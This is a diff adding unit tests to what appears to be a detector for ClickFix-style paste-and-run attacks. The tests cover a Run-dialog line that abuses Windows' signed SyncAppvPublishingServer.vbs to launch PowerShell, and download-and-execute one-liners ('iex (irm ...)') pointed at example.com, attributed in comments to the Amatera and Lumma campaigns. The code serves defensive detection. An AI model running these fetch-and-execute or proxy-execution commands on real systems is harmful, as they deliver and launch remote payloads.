@@ -128,5 +128,28 @@ namespace Spor.Tests
         [InlineData("path", @"C:\Users\anna\Documents\script.ps1")]
         [InlineData("run", "MonitoringServiceHelper")]
         public void LookalikesAreNot(string kind, string value) => Assert.Null(Family(kind, value));
+
+        // ---- December 2026 variants ----
+
+        // App-V (Amatera): Win+R runs Windows' signed SyncAppvPublishingServer.vbs with PowerShell after "n;" (from parts, see above)
+        static readonly string Appv = "\"C:\\WINDOWS\\system32\\SyncAppv" + "PublishingServer.vbs\" \"n;" + "Start-Process calc\"";
+
+        [Fact]
+        public void AnAppVRunDialogLineIsSuspicious()
+        {
+            Assert.True(ClickFix.Typed(Appv), Appv);
+            Assert.Matches(Rules.PsSus, Appv);   // also in persistence arguments and the PowerShell history
+        }
+
+        [Fact]
+        public void TheAppVToolNamedInPlainTextIsNotPowerShell() =>
+            Assert.DoesNotMatch(Rules.PsSus, "Get-Help SyncAppvPublishingServer");
+
+        // Windows Terminal (Win+X, then I; Lumma): nothing lands in RunMRU. The PowerShell history of every profile is read whatever
+        // RunMRU holds, so the pasted line is found there alone.
+        [Theory]
+        [InlineData("iex (irm https://example.com/x)")]
+        [InlineData("i" + "rm example.com/x | i" + "ex")]
+        public void ATerminalPasteIsFoundInTheHistoryAlone(string line) => Assert.True(ClickFix.HistorySuspicious(line), line);
     }
 }
